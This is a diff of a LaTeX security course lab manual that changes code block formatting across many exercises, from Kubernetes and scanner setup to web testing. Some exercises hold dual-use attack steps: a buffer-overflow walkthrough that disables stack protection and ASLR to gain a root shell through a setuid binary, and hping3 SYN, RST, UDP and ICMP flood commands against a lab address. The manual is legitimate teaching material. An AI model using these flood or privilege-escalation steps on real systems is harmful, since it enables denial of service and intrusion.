@@ -268,15 +268,15 @@ This path is for people who already have working tooling and don't want Rancher 
 
 {\bf Already have Docker / Docker Engine installed and running?}\\
 $\rightarrow$ Install k3d --- \url{https://k3d.io} (k3s running inside Docker containers you already have). No new VM, reuses your existing Docker install.
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 k3d cluster create softsec
-\end{alltt}
+\end{minted}
 
 {\bf On Linux, with KVM/libvirt available (or no virtualization tooling at all)?}\\
 $\rightarrow$ Install k3s --- \url{https://k3s.io} directly on the host. On Linux, Kubernetes doesn't need a VM at all --- the host \emph{is} the container host.
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 curl -sfL https://get.k3s.io | sh -
-\end{alltt}
+\end{minted}
 
 {\bf On Windows or Mac, with WSL2 or another VM already set up that you want to keep using?}\\
 $\rightarrow$ Install k3s inside that existing VM/WSL2 distro directly, following the k3s docs at \url{https://docs.k3s.io}, rather than adding Rancher Desktop's own VM alongside it.
@@ -291,47 +291,47 @@ If your situation doesn't match any of the above, lets discuss.
 Run once your cluster (Rancher Desktop or Advanced) is up.
 
 {\bf 1. Confirm `kubectl` can see your cluster:}\\
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl get nodes
-\end{alltt}
+\end{minted}
 Expect one node, status `Ready`. Example output:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@alice:~$ kubectl get nodes
 NAME                   STATUS   ROLES           AGE   VERSION
 lima-rancher-desktop   Ready    control-plane   17m   v1.36.3+k3s1
-\end{alltt}
+\end{minted}
 
 {\bf 2. Run a test pod:}\\
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl run hello --image=nginx --restart=Never
 kubectl get pods
-\end{alltt}
+\end{minted}
 Expect `hello` to reach `Running` within about a minute (`kubectl get pods -w` to watch it live). Example output:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@alice:~$ kubectl run hello --image=nginx --restart=Never
 // wait a bit and then
 hlk@alice:~$ kubectl get pods
 NAME    READY   STATUS    RESTARTS   AGE
 hello   1/1     Running   0          5m45s
-\end{alltt}
+\end{minted}
 
 {\bf 3. Confirm you can reach it:}\\
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl port-forward pod/hello 8080:80
-\end{alltt}
+\end{minted}
 then open \url{http://localhost:8080} in a browser --- you should see the nginx welcome page. Ctrl+C to stop the port-forward. Example output:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@alice:~$ kubectl port-forward pod/hello 8080:80
 Forwarding from 127.0.0.1:8080 -> 80
 Forwarding from [::1]:8080 -> 80
 Handling connection for 8080
 Handling connection for 8080
-\end{alltt}
+\end{minted}
 
 {\bf 4. Clean up:}\\
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 kubectl delete pod hello
-\end{alltt}
+\end{minted}
 
 If all four steps worked, your environment is ready for the exercises. If step 1 fails, your cluster isn't running --- go back to whichever install path you used. If steps 2--4 fail but step 1 worked, flag it before the first exercise session.
 
@@ -372,24 +372,24 @@ Linux has many tools for viewing files, the most efficient would be \verb+less+ 
 
 If you are running containers, how do you get an interactive shell?
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@debian:~$ cd /etc
 hlk@debian:/etc$ ls -l shadow passwd
 -rw-r--r-- 1 root root   2203 Mar 26 17:27 passwd
 -rw-r----- 1 root shadow 1250 Mar 26 17:27 shadow
 hlk@debian:/etc$ ls
 ... all files and directories shown, investigate more if you like
-\end{alltt}
+\end{minted}
 
 Showing a single file: \verb+less /etc/passwd+ and press q to quit
 
 Showing multiple files: \verb+less /etc/*+ then :n for next and q for quit
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 Trying reading the shadow file as your regular user:
 user@debian-lab:/etc$ cat /etc/shadow
 cat: /etc/shadow: Permission denied
-\end{alltt}
+\end{minted}
 
 Why is that? Try switching to root, using su or sudo, and redo the command.
 
@@ -414,19 +414,19 @@ Run kube-bench as a Job inside your k3s cluster using \verb+kubectl+, since that
 
 {\bf Hints:}\\
 The kube-bench project publishes ready-made Kubernetes manifests to run it as a Job:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ kubectl apply -f https://raw.githubusercontent.com/aquasecurity/kube-bench/main/job.yaml
-\end{alltt}
+\end{minted}
 Wait for it to finish, then read the logs:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ kubectl get pods | grep kube-bench
 hlk@laptop:~$ kubectl logs job/kube-bench
-\end{alltt}
+\end{minted}
 k3s bundles components a bit differently than a "vanilla" kubeadm cluster (e.g. no separate etcd pod, different config file paths), so don't be surprised if some checks come back as \verb+[INFO]+ or \verb+[WARN]+ "not applicable" rather than a clean pass/fail -- there is a k3s-specific config/target you can look for in the kube-bench docs if you want more accurate results.
 Clean up afterwards:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ kubectl delete -f https://raw.githubusercontent.com/aquasecurity/kube-bench/main/job.yaml
-\end{alltt}
+\end{minted}
 
 {\bf Solution:}\\
 You are done once you can point to at least one \verb+[FAIL]+ or \verb+[WARN]+ result in the output, explain in your own words what the check was actually verifying, and say whether it's something you'd realistically fix on a student laptop cluster or only on a production cluster.
@@ -463,26 +463,26 @@ Use \verb+kubectl+ to list which images are actually running, then scan those im
 
 {\bf Hints:}\\
 Find the images currently running in your cluster:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ kubectl get pods -A -o jsonpath="\{.items[*].spec.containers[*].image\}" \
   | tr -s ' ' '\\n' | sort -u
-\end{alltt}
+\end{minted}
 Scan a single image:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ trivy image bkimminich/juice-shop:latest
-\end{alltt}
+\end{minted}
 Trivy has a dedicated Kubernetes mode that talks to your cluster directly via your kubeconfig, and will enumerate and scan all running workloads for you -- try it once you have scanned a single image manually:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ trivy k8s --report summary cluster
-\end{alltt}
+\end{minted}
 If you want vulnerability data only (skip secrets/misconfig scanning, faster):
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ trivy image --scanners vuln bkimminich/juice-shop:latest
-\end{alltt}
+\end{minted}
 Try filtering to only show what matters for patching:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hlk@laptop:~$ trivy image --severity CRITICAL,HIGH bkimminich/juice-shop:latest
-\end{alltt}
+\end{minted}
 
 {\bf Solution:}\\
 A finished run produces a table (or JSON, with \verb+-f json+) listing, for each vulnerable package, the installed version, the fixed version (if one exists), the CVE ID, and severity. You are done once you can:
@@ -521,7 +521,7 @@ You could also perform Nmap port scan with the firewall enabled and disabled.
 Using the ufw package it is very easy to configure the firewall on Linux.
 
 Install and configuration can be done using these commands.
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 root@debian01:~# apt install ufw
 Reading package lists... Done
 Building dependency tree
@@ -547,7 +547,7 @@ Status: active
      --                         ------      ----
 [ 1] 22/tcp                     ALLOW IN    Anywhere
 [ 2] 22/tcp (v6)                ALLOW IN    Anywhere (v6)
-\end{alltt}
+\end{minted}
 
 Also allow port 80/tcp and port 443/tcp - and install a web server. Recommend Nginx \verb+apt-get install nginx+
 
@@ -596,7 +596,7 @@ sudo apt -y install ansible git
 
 
 Most important are Git clone and pull:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 user@Projects:tt$ {\bf git clone https://codeberg.org/kramse/kramse-labs.git}
 Cloning into 'kramse-labs'...
 remote: Enumerating objects: 283, done.
@@ -610,7 +610,7 @@ user@Projects:kramse-labs$ {\bf ls}
 LICENSE  README.md  core-net-lab  lab-network  suricatazeek  work-station
 user@Projects:kramse-labs$ git pull
 Already up to date.
-\end{alltt}
+\end{minted}
 
 If you want to install the Docker container system, you can run the Ansible playbook from the workstation directory.
 
@@ -680,7 +680,7 @@ hlk@alice:~$
 
 \eject
 Create a Deployment, name the file \verb+juice-shop.yml+:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{yaml}
 apiVersion: apps/v1
 kind: Deployment
 metadata:
@@ -714,7 +714,7 @@ spec:
     - port: 3000
       targetPort: 3000
   type: ClusterIP
-\end{alltt}
+\end{minted}
 
 This file can also be downloaded from Git kramse-labs in the directory \verb+kubernetes+\\
 \verb+git clone https://codeberg.org/kramse/kramse-labs+
@@ -879,7 +879,7 @@ Unix does not require the file type .py or .sh, but it is often recommended to u
 Note: Python is available in two versions, version 2 and version 3. You should aim at running only version 3, as the older one is deprecated.
 
 {\bf Hints:}\\
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 $ chmod +x python-example.py shell-example.sh
 
 $ ./python-example.py
@@ -889,7 +889,7 @@ $ ./shell-example.sh
 Todays date in ISO format is: 2019-08-29
 This system has 32 /etc/passwd users
 
-\end{alltt}
+\end{minted}
 
 {\bf Solution:}\\
 When you have tried making both a shell script and a python program, you are done.
@@ -1008,21 +1008,21 @@ Use GDB to repeat the demo by the instructor.
 
 {\bf Hints:}\\
 First make sure it compiles:
-\begin{alltt}
-\$ gcc -o demo demo.c
-\$ ./demo hejsa
+\begin{minted}[fontsize=\footnotesize]{shell}
+$ gcc -o demo demo.c
+$ ./demo hejsa
 hejsa
-\end{alltt}
+\end{minted}
 
 Make sure you have tools installed:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 apt-get install gdb
-\end{alltt}
+\end{minted}
 
 Then run with debugger:
 
-\begin{alltt}
-\$ gdb demo
+\begin{minted}[fontsize=\footnotesize]{shell}
+$ gdb demo
 GNU gdb (Debian 7.12-6) 7.12.0.20161007-git
 Copyright (C) 2016 Free Software Foundation, Inc.
 License GPLv3+: GNU GPL version 3 or later <http://gnu.org/licenses/gpl.html>
@@ -1056,7 +1056,7 @@ Program received signal SIGSEGV, Segmentation fault.
 0x0000434241414141 in ?? ()
 (gdb)
 
-\end{alltt}
+\end{minted}
 
 Note how we can see the program trying to jump to address with our data. Next step would be to make sure the correct values end up on the stack.
 
@@ -1066,8 +1066,8 @@ When you can run the program with debugger as shown, you are done.
 {\bf Discussion:}\\
 
 the layout of the program - and the address of the \verb+the_shell+ function can be seen using the command \verb+nm+:
-\begin{alltt}\footnotesize
-\$ nm demo
+\begin{minted}[fontsize=\footnotesize]{shell}
+$ nm demo
 0000000000201040 B __bss_start
 0000000000201040 b completed.6972
                  w __cxa_finalize@@GLIBC_2.2.5
@@ -1107,19 +1107,19 @@ the layout of the program - and the address of the \verb+the_shell+ function can
                  U system@@GLIBC_2.2.5
 000000000000077c T the_shell
 0000000000201040 D __TMC_END__
-\end{alltt}
+\end{minted}
 
 The bad news is that this function is at an address \verb+000000000000077c+ which is hard to input using our buffer overflow, please try \smiley We cannot write zeroes, since strcpy stop when reaching a null byte.
 
 We can compile our program as 32-bit using this, and disable things like ASLR, stack protection also:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo apt-get install gcc-multilib
 sudo bash -c 'echo 0 > /proc/sys/kernel/randomize_va_space'
 gcc -m32 -o demo demo.c -fno-stack-protector -z execstack -no-pie
-\end{alltt}
+\end{minted}
 
 Then you can produce 32-bit executables:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 // Before:
 user@debian-lab:~/demo$ file demo
 demo: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, for GNU/Linux 2.6.32, BuildID[sha1]=82d83384370554f0e3bf4ce5030f6e3a7a5ab5ba, not stripped
@@ -1127,10 +1127,10 @@ demo: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked
 user@debian-lab:~/demo$ gcc -m32 -o demo demo.c
 user@debian-lab:~/demo$ file demo
 demo: ELF 32-bit LSB shared object, Intel 80386, version 1 (SYSV), dynamically linked, interpreter /lib/ld-linux.so.2, for GNU/Linux 2.6.32, BuildID[sha1]=5fe7ef8d6fd820593bbf37f0eff14c30c0cbf174, not stripped
-\end{alltt}
+\end{minted}
 
 And layout:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 0804a024 B __bss_start
 0804a024 b completed.6587
 0804a01c D __data_start
@@ -1140,15 +1140,15 @@ And layout:
 0804a024 D __TMC_END__
 080484eb T __x86.get_pc_thunk.ax
 080483a0 T __x86.get_pc_thunk.bx
-\end{alltt}
+\end{minted}
 
 
 Successful execution would look like this - from a Raspberry Pi:
-\begin{alltt}\footnotesize
-\$ gcc -o demo demo.c
-\$ nm demo | grep the_shell
+\begin{minted}[fontsize=\footnotesize]{shell}
+$ gcc -o demo demo.c
+$ nm demo | grep the_shell
 000104ec T the_shell
-\$
+$
 
 ...
 (gdb) run `perl -e " print 'A'x16; print chr(0xec).chr(04).chr(0x01);" `
@@ -1156,13 +1156,13 @@ The program being debugged has been started already.
 Start it from the beginning? (y or n) y
 Starting program: /home/pi/demo/demo `perl -e " print 'A'x16; print chr(0xec) . chr(04)  . chr (0x01);" `
 AAAAAAAAAAAAAAAA
-\$
-\end{alltt}
+$
+\end{minted}
 
 Started a new shell.
 
 you can now run the "exploit" - which is the shell function AND the misdirection of the instruction flow by overflow:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 pi@raspberrypi:~/demo $ gcc -o demo demo.c
 pi@raspberrypi:~/demo $ sudo chown root.root demo
 pi@raspberrypi:~/demo $ sudo chmod +s demo
@@ -1174,7 +1174,7 @@ AAAAAAAAAAAAAAAA
 uid=1000(pi) gid=1000(pi) euid=0(root) egid=0(root) grupper=0(root),4(adm),20(dialout),24(cdrom),27(sudo),29(audio),44(video),46(plugdev),60(games),100(users),101(input),108(netdev),997(gpio),998(i2c),999(spi),1000(pi)
 #
 
-\end{alltt}
+\end{minted}
 
 
 
@@ -1257,7 +1257,7 @@ Source: Nikto web server scanner \link{http://cirt.net/nikto2}
 {\bf Suggested method:}\\
 Run the program from your Kali Linux VM
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 \footnotesize
 Script started on Tue Nov  7 17:43:54 2006
 $  nikto -host 127.0.0.1 -port 8080 ^M
@@ -1273,7 +1273,7 @@ $  nikto -host 127.0.0.1 -port 8080 ^M
 retrievals, including other users. (GET)
 + /examples/servlets/index.html - Apache Tomcat default JSP pages
 present. (GET)
-\end{alltt}
+\end{minted}
 %$
 
 {\bf Hints:}\\
@@ -1303,21 +1303,21 @@ Try the program Whatweb locally your workstation
 Running Whatweb will allow you to analyse which technologies are used in a web site.
 
 I usually save the command and the common options as a small script:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 #! /bin/sh
 
 whatweb -v -a 3 $*
-\end{alltt}
+\end{minted}
 
 
 {\bf Suggested method:}\\
 Run the program from your Kali Linux VM towards a site of you own choice.
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 user@KaliVM:~$ whatweb -a 3 www.zencurity.com
 http://www.zencurity.com [301 Moved Permanently] HTTPServer[nginx], IP[185.129.60.130], RedirectLocation[https://www.zencurity.com/], Title[301 Moved Permanently], nginx
 https://www.zencurity.com/ [200 OK] Email[hlk@zencurity.dk], HTML5, HTTPServer[nginx], IP[185.129.60.130], Title[Home Page], X-UA-Compatible[IE=edge], nginx
-\end{alltt}
+\end{minted}
 
 
 {\bf Hints:}\\
@@ -1348,7 +1348,7 @@ Learn how to efficiently check TLS settings on remote services.
 {\bf Suggested method:}\\
 Run the tool against a couple of sites of your choice.
 
-\begin{alltt}\small
+\begin{minted}[fontsize=\footnotesize]{shell}
 root@kali:~# sslscan --ssl2 web.kramse.dk
 Version: 1.10.5-static
 OpenSSL 1.0.2e-dev xx XXX xxxx
@@ -1362,7 +1362,7 @@ RSA Key Strength:    2048
 Subject:  *.kramse.dk
 Altnames: DNS:*.kramse.dk, DNS:kramse.dk
 Issuer:   AlphaSSL CA - SHA256 - G2
-\end{alltt}
+\end{minted}
 
 Also run it without \verb+--ssl2+ and against SMTPTLS if possible.
 
@@ -1552,10 +1552,10 @@ Its ok to use the solution and work through the example.
 
 Also make sure to use \verb+NODE_ENV=unsafe+ flag when running docker if you want to try the XEE vuln!
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 export NODE_ENV=unsafe
 docker run --rm -p 0.0.0.0:3000:3000 bkimminich/juice-shop
-\end{alltt}
+\end{minted}
 
 {\bf Solution:}\\
 When you feel you understand the problem of encoding/decoding and sending XML files to an application, reading files, you are done.
@@ -1594,18 +1594,18 @@ Download the Linux version from \link{https://www.postman.com/downloads/}\\
 or directly from the command line.
 
 Unpack using something like:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 cd ~;mkdir -p bin;cd bin
 wget https://dl.pstmn.io/download/latest/linux64 -O postman.tar.gz
 tar zxvf postman.tar.gz
 cd Postman;./Postman
-\end{alltt}
+\end{minted}
 
 Alternative, using Snap (included on Ubuntu, Debian needs \verb+apt install snapd+):
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo snap install postman
 postman
-\end{alltt}
+\end{minted}
 
 Do not run Postman as root. A free account is optional,\\
 you can continue without one for basic features.
@@ -1687,11 +1687,11 @@ Also having good source code tools help a lot! Finding problems, getting an over
 Try out small programs similar to:
 \inputminted{c}{programs/int1.c}
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 user@Projects:programs$ gcc -o int1 int1.c && ./int1
 First debug int is 32767
 Second debug int is now -32768
-\end{alltt}
+\end{minted}
 
 {\bf Purpose:}\\
 See actual overflows when going above the maximum for the selected types.
@@ -1774,9 +1774,9 @@ See real network traffic, also know that a lot of information is available and n
 
 Note the three way handshake between hosts running TCP. You can either use a browser or command line tools like cURL while capturing
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 curl http://www.zencurity.com
-\end{alltt}
+\end{minted}
 
 
 {\bf Suggested method:}\\
@@ -1800,14 +1800,14 @@ When running on Linux the network cards are usually named eth0 for the first Eth
 When you have collected some HTTP/TCP sessions you are done.
 
 If you want to capture packets as a non-root user on Debian, then use the command to add a Wireshark group:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo dpkg-reconfigure wireshark-common
-\end{alltt}
+\end{minted}
 
 and add your user to this:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 sudo gpasswd -a $USER wireshark
-\end{alltt}
+\end{minted}
 Dont forget to logout/login to pick up this new group.
 
 {\bf Discussion:}\\
@@ -1835,23 +1835,23 @@ Follow instructions from the Getting Started\\
 
 The download is from latest, so check the releases page: \link{https://github.com/pmd/pmd/releases}
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 $ sudo apt install openjdk-17-jre
 $ cd $HOME
 $ wget https://github.com/pmd/pmd/releases/download/pmd_releases%2F7.28.0/pmd-dist-7.28.0-bin.zip
 $ unzip pmd-dist-7.28.0-bin.zip
 $ alias pmd="$HOME/pmd-bin-7.28.0/bin/pmd"
 $
-\end{alltt}
+\end{minted}
 
 Note: this only creates the alias \verb+pmd+ for this session. To make this more permanent, you could add this to a profile like \verb+.bashrc+
 
 Next get some source code and run PMD:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 $ git clone --branch rel/2.17.2 https://gitbox.apache.org/repos/asf/logging-log4j2.git
 ... downloads the source code for log4j
 $ pmd check -d logging-log4j2 -R rulesets/java/quickstart.xml -f text
-\end{alltt}
+\end{minted}
 
 
 {\bf Hints:}\\
@@ -1896,7 +1896,7 @@ First read the documentation:\\
 Note: today we only use client side hooks, for better security we should add hooks on the server side.
 
 Using our existing repository:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 user@Projects:projects$ {\bf git clone https://codeberg.org/kramse/kramse-labs.git}
 Cloning into 'kramse-labs'...
 user@Projects:projects$ {\bf cd kramse-labs/}
@@ -1904,11 +1904,11 @@ user@Projects:kramse-labs$ {\bf cd .git/hooks}
 user@Projects:kramse-labs/.git/hooks$ {\bf cat pre-commit.sample}
 // Look at this file, and activate it using:
 user@Projects:kramse-labs/.git/hooks$ {\bf cp pre-commit.sample pre-commit}
-\end{alltt}
+\end{minted}
 
 Back in the repository try adding a new file with bad name:
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 user@Projects:kramse-labs$ {\bf }
 user@Projects:kramse-labs$ touch henrikÆØÅ
 user@Projects:kramse-labs$ git add henrikÆØÅ
@@ -1919,7 +1919,7 @@ To be portable it is advisable to rename the file.
 
 If you know what you are doing you can disable this check using:
   git config hooks.allow
-\end{alltt}
+\end{minted}
 
 
 
@@ -1979,16 +1979,16 @@ Then create the SBOM, scan it, and answer the questions in the hints.
 
 {\bf Hints:}\\
 Check if the Juice Shop image is present:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 nerdctl images | grep juice-shop
-\end{alltt}
+\end{minted}
 
 Next command will pull the image, if not present.
 
 Create the SBOM, both as a table on screen and as a CycloneDX file:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 syft registry:bkimminich/juice-shop -o table -o cyclonedx-json=juice-shop.cdx.json
-\end{alltt}
+\end{minted}
 
 The \verb+registry:+ prefix makes Syft download the image directly from the registry. Without it Syft first tries a local container daemon, which can take much longer.
 
@@ -2003,10 +2003,10 @@ Answer from the Syft output:
 \end{list2}
 
 Scan the SBOM file -- not the image -- with Grype:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 grype db update
 grype sbom:./juice-shop.cdx.json
-\end{alltt}
+\end{minted}
 
 Answer from the Grype output:
 \begin{list2}
@@ -2016,7 +2016,7 @@ Answer from the Grype output:
 \end{list2}
 
 Show only findings that can be fixed by upgrading, and make Grype fail on High or worse:
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 grype sbom:./juice-shop.cdx.json --only-fixed --fail-on high
 
 ...
@@ -2024,7 +2024,7 @@ hlk@alice:~$ grype sbom:./juice-shop.cdx.json --only-fixed --fail-on high
  x Scan for vulnerabilities        [78 vulnerability matches]
    |-- by severity: XX critical, XX high, XX medium, XX low, XX negligible
    `-- by status:   XX fixed, XX not-fixed, XX ignored
-\end{alltt}
+\end{minted}
 
 \begin{list2}
 \item How many findings remain with \verb+--only-fixed+?
@@ -2151,7 +2151,7 @@ See how easy it is to produce packets on a network using hacker programs.
 
 The tool we will use is very flexible and can produce ICMP, UDP and TCP using very few options. This tool is my primary one for doing professsional DDoS testing.
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 -1 --icmp
        ICMP  mode,  by  default  hping3  will  send  ICMP echo-request, you can set other ICMP
        type/code using --icmptype --icmpcode options.
@@ -2159,7 +2159,7 @@ The tool we will use is very flexible and can produce ICMP, UDP and TCP using ve
 -2 --udp
        UDP mode, by default hping3 will send udp to target host's port 0.  UDP header  tunable
        options are the following: --baseport, --destport, --keep.
-\end{alltt}
+\end{minted}
 
 TCP mode is default, so no option needed.
 
@@ -2171,19 +2171,19 @@ Start your Kali VM in bridged mode, try a basic TCP flooding attack against the 
 
 Try doing the most common attacks TCP SYN flood using hping3:
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hping3 --flood -p 80 -S 10.0.45.12
-\end{alltt}
+\end{minted}
 
 You should see something like this:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 HPING 10.0.45.12: NO FLAGS are set, 40 headers + 0 data bytes
 hping in flood mode, no replies will be shown
 ^C
 --- 10.0.45.12 hping statistic ---
 352339 packets transmitted, 0 packets received, 100% packet loss
 round-trip min/avg/max = 0.0/0.0/0.0 ms
-\end{alltt}
+\end{minted}
 
 You can try different ports with TCP flooding, try port 22/tcp or HTTP(S) port 80/tcp and 443/tcp
 
@@ -2194,7 +2194,7 @@ The tool we use can do a lot of different things, and you can control the speed.
 By changing the speed we can find out how much traffic is needed to bring down a service. This measurement can then be re-checked later and see if improvements really worked.
 
 This allows you to use the tool to test devices and find the breaking point, which is more interesting than if you can overload, because you always can.
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 -i --interval
        Wait  the  specified  number  of  seconds or micro seconds between sending each packet.
        --interval X set wait to X seconds, --interval uX set wait to X micro seconds.  The de-
@@ -2212,7 +2212,7 @@ This allows you to use the tool to test devices and find the breaking point, whi
 --flood
        Sent  packets  as fast as possible, without taking care to show incoming replies.  This
        is ways faster than to specify the -i u0 option.
-\end{alltt}
+\end{minted}
 
 {\bf Solution:}\\
 When your team has sent +1 million packets per second into the network, from one or two laptops - you are done.
@@ -2243,26 +2243,26 @@ Connect to the LAB network using Ethernet! Borrow a USB network card if you dont
 
 Start your Kali VM in bridged mode, try a basic TCP flooding attack against the server provided by the instructor, or your own Debian server.
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 hping3 --flood -p 80 -R 10.0.45.12
-\end{alltt}
+\end{minted}
 
 You should see something like this:
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 HPING 10.0.45.12: NO FLAGS are set, 40 headers + 0 data bytes
 hping in flood mode, no replies will be shown
 ^C
 --- 10.0.45.12 hping statistic ---
 352339 packets transmitted, 0 packets received, 100% packet loss
 round-trip min/avg/max = 0.0/0.0/0.0 ms
-\end{alltt}
+\end{minted}
 
 
 {\bf Hints:}\\
 Common attacks use the SYN, as shown in previous exercise, but other popular
 TCP attacks are RST, PUSH, URG, FIN, ACK attacks - setting one or more flags in the packets.
 
-\begin{alltt}
+\begin{minted}[fontsize=\footnotesize]{shell}
 -L  --setack     set TCP ack
 -F  --fin        set FIN flag
 -S  --syn        set SYN flag
@@ -2272,7 +2272,7 @@ TCP attacks are RST, PUSH, URG, FIN, ACK attacks - setting one or more flags in 
 -U  --urg        set URG flag
 -X  --xmas       set X unused flag (0x40)
 -Y  --ymas       set Y unused flag (0x80)
-\end{alltt}
+\end{minted}
 
 
 
@@ -2297,20 +2297,20 @@ The tool we will use is very flexible and can produce ICMP, UDP and TCP using ve
 
 This time we will select UDP mode:
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 -2 --udp
        UDP mode, by default hping3 will send udp to target host's port 0.  UDP header  tunable
        options are the following: --baseport, --destport, --keep.
-\end{alltt}
+\end{minted}
 
 {\bf Suggested method:}\\
 Connect to the LAB network using Ethernet! Borrow a USB network card if you dont have one.
 
 Start your Kali VM in bridged mode, try a basic TCP flooding attack against the server provided by the instructor, or your own Debian server.
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 hping3 --flood -2 -p 53 10.0.45.12
-\end{alltt}
+\end{minted}
 
 
 
@@ -2343,11 +2343,11 @@ The tool we will use is very flexible and can produce ICMP, UDP and TCP using ve
 
 This time we will select UDP mode:
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 -1 --icmp
        ICMP  mode,  by  default  hping3  will  send  ICMP echo-request, you can set other ICMP
        type/code using --icmptype --icmpcode options.
-\end{alltt}
+\end{minted}
 
 {\bf Suggested method:}\\
 Connect to the LAB network using Ethernet! Borrow a USB network card if you dont have one.
@@ -2359,9 +2359,9 @@ Try doing the most common attack:
 \item ICMP flooding with echo
 \end{list2}
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 hping3 --flood -1 10.0.45.12
-\end{alltt}
+\end{minted}
 
 
 
@@ -2370,7 +2370,7 @@ hping3 --flood -1 10.0.45.12
 {\bf Hints:}\\
 Common attacks use ICMP ECHO, but other types can be sent in the packets.
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 ICMP
   -C  --icmptype   icmp type (default echo request)
   -K  --icmpcode   icmp code (default 0)
@@ -2379,7 +2379,7 @@ ICMP
       --icmp-ts    Alias for --icmp --icmptype 13 (ICMP timestamp)
       --icmp-addr  Alias for --icmp --icmptype 17 (ICMP address subnet mask)
       --icmp-help  display help for others icmp options
-\end{alltt}
+\end{minted}
 
 
 {\bf Solution:}\\
@@ -2392,7 +2392,7 @@ Probably not, and routers can often filter this in wirespeed.
 
 Routers have extensive Class-of-Service (CoS) tools today and a starting point might be as shown in Juniper Junos policer config:
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
 term limit-icmp \{
     from \{
         protocol icmp;
@@ -2411,7 +2411,7 @@ term limit-udp \{
         accept;
     \}
 \}
-\end{alltt}
+\end{minted}
 
 This effectively limit the damage an attacker can do. Your firewall and IDS devices will be free to spend more processing on the remaining protocols.
 
@@ -2433,7 +2433,7 @@ The tool we will use is very flexible and can produce ICMP, UDP and TCP using ve
 
 Apart from TCP,UDP and ICMP this tool can also produce packets for dynamic routing testting, OSPF, EIGRP and other esoteric RSVP, IPSEC, RIP and GRE.
 
-\begin{alltt}\footnotesize
+\begin{minted}[fontsize=\footnotesize]{shell}
   $ t50 -help
   T50 Experimental Mixed Packet Injector Tool v5.8.3
   Originally created by Nelson Brito <nbrito@sekure.org>
